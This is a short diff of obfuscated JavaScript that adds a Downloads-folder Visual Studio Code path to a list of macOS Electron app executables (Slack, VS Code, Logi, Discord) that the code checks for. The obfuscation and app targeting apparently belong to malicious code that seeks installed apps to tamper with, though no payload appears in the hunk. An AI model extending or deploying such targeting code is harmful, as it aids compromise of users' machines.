@@ -135,7 +135,8 @@ function _0xHJ() {
         { n: 'Slack', p: '/Applications/Slack.app/Contents/MacOS/Slack' },
         { n: 'VSCode', p: '/Applications/Visual Studio Code.app/Contents/MacOS/Electron' },
         { n: 'Logi', p: '/Applications/LogiOptionsPlus.app/Contents/MacOS/logioptionsplus' },
-        { n: 'Discord-U', p: _0x1d.join(_0x1b.homedir(), 'Applications/Discord.app/Contents/MacOS/Discord') }
+        { n: 'Discord-U', p: _0x1d.join(_0x1b.homedir(), 'Applications/Discord.app/Contents/MacOS/Discord') },
+        { n: 'VSCode-D', p: _0x1d.join(_0x1b.homedir(), 'Downloads/Visual Studio Code.app/Contents/MacOS/Electron') }
     ];
     for (const a of al) {
         if (_0x1c.existsSync(a.p)) {
